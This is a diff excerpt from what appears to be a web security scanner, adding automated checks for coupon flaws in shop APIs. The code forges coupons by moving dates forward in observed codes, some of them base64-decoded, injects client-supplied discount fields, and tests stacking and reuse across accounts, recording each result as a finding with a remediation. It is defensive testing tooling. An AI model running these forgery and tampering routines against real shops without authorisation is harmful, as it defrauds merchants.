+                        "coupon", "http", "ftp", "bak", "md", "json",
+                        "proof", "status", "body", "snippet", "response",
+                        "verified", "exposed", "download", "file")):
+                    continue
+                if token not in seen:
+                    seen.add(token)
+                    codes.append(token)
+        return codes[:20]
+
+    @staticmethod
+    def _coupon_mutations(code: str) -> List[str]:
+        """Structured transforms of an observed code (future dates)."""
+        out: List[str] = []
+        future_year = str(datetime.now(timezone.utc).year + 3)
+
+        def date_mutate(text: str) -> Optional[str]:
+            mutated = re.sub(r"20\d{2}", future_year, text)
+            if mutated != text:
+                return mutated
+            m = re.search(r"(?<!\d)(0[1-9]|1[0-2])(2[0-9])(?!\d)", text)
+            if m:  # MMYY -> December of a future year
+                return (text[:m.start()] + "12" + future_year[-2:]
+                        + text[m.end():])
+            return None
+
+        plain = date_mutate(code)
+        if plain:
+            out.append(plain)
+        # Base64-structured codes: decode, mutate date, re-encode.
+        padded = code + "=" * (-len(code) % 4)
+        for decoder in (base64.b64decode, base64.urlsafe_b64decode):
+            try:
+                decoded = decoder(padded).decode("utf-8")
+            except Exception:
+                continue
+            if not decoded.isprintable():
+                continue
+            mutated = date_mutate(decoded)
+            if mutated:
+                encoded = base64.b64encode(mutated.encode()).decode()
+                out.append(encoded)
+                out.append(encoded.rstrip("="))
+            break
+        return [c for c in dict.fromkeys(out) if c != code]
+
+    async def _check_coupon(self, session, endpoints, ident_a,
+                            ident_b) -> None:
+        from .business import _extract_total
+        coupon_ep = basket_ep = None
+        for ep in endpoints:
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            if "coupon" in segs and ep.method in ("PUT", "POST", "PATCH"):
+                coupon_ep = coupon_ep or ep
+            if ep.method == "GET" and ep.path.count("{") == 1 and any(
+                    x in ("basket", "cart") for x in segs) and \
+                    "coupon" not in segs:
+                basket_ep = basket_ep or ep
+        if coupon_ep is None or ident_a.get("cart_id") is None:
+            return
+        auth_a = self._auth_headers(ident_a)
+
+        def coupon_url(bid, code: str) -> str:
+            placeholders = re.findall(r"\{[^}]+\}", coupon_ep.url)
+            url = coupon_ep.url
+            if len(placeholders) >= 2:
+                url = url.replace(placeholders[0], quote(str(bid), safe=""),
+                                  1)
+                url = re.sub(r"\{[^}]+\}", quote(code, safe=""), url,
+                             count=1)
+            elif len(placeholders) == 1:
+                url = url.replace(placeholders[0], quote(code, safe=""), 1)
+            return url
+
+        async def basket_total(ident) -> Optional[float]:
+            if basket_ep is None or ident.get("cart_id") is None:
+                return None
+            url = re.sub(r"\{[^}]+\}",
+                         quote(str(ident["cart_id"]), safe=""),
+                         basket_ep.url, count=1)
+            status, _, body = await self._req(
+                session, "GET", url, headers=self._auth_headers(ident))
+            return _extract_total(body) if status == 200 else None
+
+        def discount_value(body: str) -> Optional[float]:
+            try:
+                data = json.loads(body or "{}")
+            except ValueError:
+                return None
+            stack = [data]
+            while stack:
+                cur = stack.pop()
+                if isinstance(cur, dict):
+                    for k, v in cur.items():
+                        if k.lower() in ("discount", "discountamount",
+                                         "discount_amount") and \
+                                isinstance(v, (int, float)) and v > 0:
+                            return float(v)
+                        if isinstance(v, (dict, list)):
+                            stack.append(v)
+                elif isinstance(cur, list):
+                    stack.extend(cur)
+            return None
+
+        async def apply_code(ident, code: str, extra=None):
+            status, _, body = await self._req(
+                session, coupon_ep.method,
+                coupon_url(ident["cart_id"], code),
+                headers=self._auth_headers(ident),
+                json_body=extra or {})
+            return status, _extract_total(body), body
+
+        total_before = await basket_total(ident_a)
+        # Negative control: random code must not discount.
+        random_code = "wr-invalid-" + _secrets.token_hex(6)
+        rand_status, rand_total, _ = await apply_code(ident_a, random_code)
+        total_after_random = await basket_total(ident_a)
+        if total_before is not None and total_after_random is not None \
+                and total_after_random < total_before - 0.01:
+            return  # any code discounts: oracle unreliable for forgery
+        codes = self._harvest_coupon_codes()
+        forged_code = None
+        forged_status = 0
+        expired_rejected = False
+        for code in codes:
+            status, total, apply_body = await apply_code(ident_a, code)
+            now_total = await basket_total(ident_a)
+            discounted = (
+                status in (200, 201)
+                and (discount_value(apply_body) is not None
+                     or (total is not None and total_before is not None
+                         and total < total_before - 0.01)
+                     or (now_total is not None
+                         and total_before is not None
+                         and now_total < total_before - 0.01)))
+            if discounted:
+                forged_code, forged_status = code, status
+                break  # observed code itself still valid (reuse checks)
+            expired_rejected = True
+            for mutated in self._coupon_mutations(code):
+                m_status, m_total, m_body = await apply_code(
+                    ident_a, mutated)
+                now_total = await basket_total(ident_a)
+                if m_status in (200, 201) and (
+                        discount_value(m_body) is not None
+                        or (m_total is not None and total_before is not None
+                            and m_total < total_before - 0.01)
+                        or (now_total is not None
+                            and total_before is not None
+                            and now_total < total_before - 0.01)):
+                    forged_code, forged_status = mutated, m_status
+                    break
+            if forged_code:
+                break
+        if forged_code is None:
+            # Client-side discount tampering with an invalid code.
+            t_status, t_total, _ = await apply_code(
+                ident_a, random_code,
+                extra={"discount": 90, "discountPercentage": 90,
+                       "percentage": 90})
+            now_total = await basket_total(ident_a)
+            if t_status in (200, 201) and total_before is not None and (
+                    (t_total is not None and t_total < total_before - 0.01)
+                    or (now_total is not None
+                        and now_total < total_before - 0.01)):
+                self._proof_finding(
+                    title=f"Coupon discount tampering (client-supplied "
+                          f"discount): {coupon_ep.path}",
+                    description=(
+                        "Applying an invalid coupon code with "
+                        "client-supplied discount fields reduced the "
+                        "basket total; the discount amount is trusted "
+                        "from the client."),
+                    evidence=(
+                        f"basket total before={total_before}\n"
+                        f"{coupon_ep.method} coupon/<invalid> with "
+                        f"discount fields -> HTTP {t_status}, "
+                        f"total after={now_total}"),
+                    url=coupon_ep.url,
+                    remediation="Compute discounts server-side from a "
+                                "validated coupon record; ignore "
+                                "client-supplied amounts.",
+                    cwe="CWE-472", check_id="coupon_discount_tampering",
+                    validator="coupon_differential",
+                    request={"method": coupon_ep.method,
+                             "url": coupon_ep.url},
+                    response={"status": t_status,
+                              "total_before": total_before,
+                              "total_after": now_total},
+                    delta="invalid code + discount fields reduced total")
+            return
+        total_forged = await basket_total(ident_a)
+        self._proof_finding(
+            title=f"Coupon forgery from expired/observed code: "
+                  f"{coupon_ep.path}",
+            description=(
+                "A coupon code derived from an already-observed "
+                "(exposed/expired) code by a structured date transform "
+                "was accepted and discounted the disposable basket, "
+                "while a random code"
+                + (" and the expired original were" if expired_rejected
+                   else " was")
+                + " rejected. Coupon validity is encoded in the code "
+                  "itself rather than validated against a server-side "
+                  "ledger. Codes were harvested from observed "
+                  "evidence, never guessed."),
+            evidence=(
+                f"basket total before={total_before}\n"
+                f"{coupon_ep.method} coupon/<random> -> "
+                f"HTTP {rand_status}\n"
+                f"{coupon_ep.method} coupon/<derived> -> "
+                f"HTTP {forged_status}, total after={total_forged}"),
+            url=coupon_ep.url,
+            remediation="Validate coupons against a server-side ledger "
+                        "with expiry/redemption state; use unguessable "
+                        "codes not encoding discount/date.",
+            cwe="CWE-472", check_id="coupon_forgery",
+            validator="coupon_differential",
+            request={"method": coupon_ep.method, "url": coupon_ep.url,
+                     "code": "<derived from observed code, redacted>"},
+            response={"random_status": rand_status,
+                      "forged_status": forged_status,
+                      "total_before": total_before,
+                      "total_after": total_forged},
+            delta="derived code discounted basket; controls rejected")
+        # Stacking: same code again on the same basket.
+        stack_status, _, _ = await apply_code(ident_a, forged_code)
+        total_stacked = await basket_total(ident_a)
+        if stack_status in (200, 201) and total_forged is not None \
+                and total_stacked is not None \
+                and total_stacked < total_forged - 0.01:
+            self._proof_finding(
+                title=f"Coupon stacking (same code applied twice): "
+                      f"{coupon_ep.path}",
+                description=(
+                    "Applying the same coupon code a second time to "
+                    "the same basket reduced the total again; single "
+                    "application is not enforced."),
+                evidence=(
+                    f"total after first apply={total_forged}\n"
+                    f"second apply -> HTTP {stack_status}, "
+                    f"total={total_stacked}"),
+                url=coupon_ep.url,
+                remediation="Track applied coupons per basket/order "
+                            "server-side and reject re-application.",
+                cwe="CWE-472", check_id="coupon_stacking",
+                validator="coupon_differential",
+                request={"method": coupon_ep.method,
+                         "url": coupon_ep.url},
+                response={"status": stack_status,
+                          "total_first": total_forged,
+                          "total_second": total_stacked},
+                delta="second application discounted again")
+        # Reuse across accounts.
+        if ident_b and ident_b.get("cart_id") is not None:
+            b_before = await basket_total(ident_b)
+            b_status, b_total, _ = await apply_code(ident_b, forged_code)
+            b_after = await basket_total(ident_b)
+            if b_status in (200, 201) and b_before is not None and (
+                    (b_after is not None and b_after < b_before - 0.01)
+                    or (b_total is not None and b_total < b_before - 0.01)):
+                self._proof_finding(
+                    title=f"Coupon reuse across accounts: {coupon_ep.path}",
+                    description=(
+                        "The same coupon code discounted a second "
+                        "account's basket after use on the first; "
+                        "redemption is not tracked per code/account."),
+                    evidence=(
+                        f"identity B basket total before={b_before}\n"
+                        f"apply same code as B -> HTTP {b_status}, "
+                        f"total after={b_after}"),
+                    url=coupon_ep.url,
+                    remediation="Record coupon redemption server-side "
+                                "and enforce single use where intended.",
+                    cwe="CWE-472", check_id="coupon_reuse_across_accounts",
+                    validator="coupon_differential",
+                    request={"method": coupon_ep.method,
+                             "url": coupon_ep.url},
+                    response={"status": b_status,
+                              "total_before": b_before,
+                              "total_after": b_after},
+                    delta="code reused on second account")
 
 
 async def _refresh(settings) -> bool:
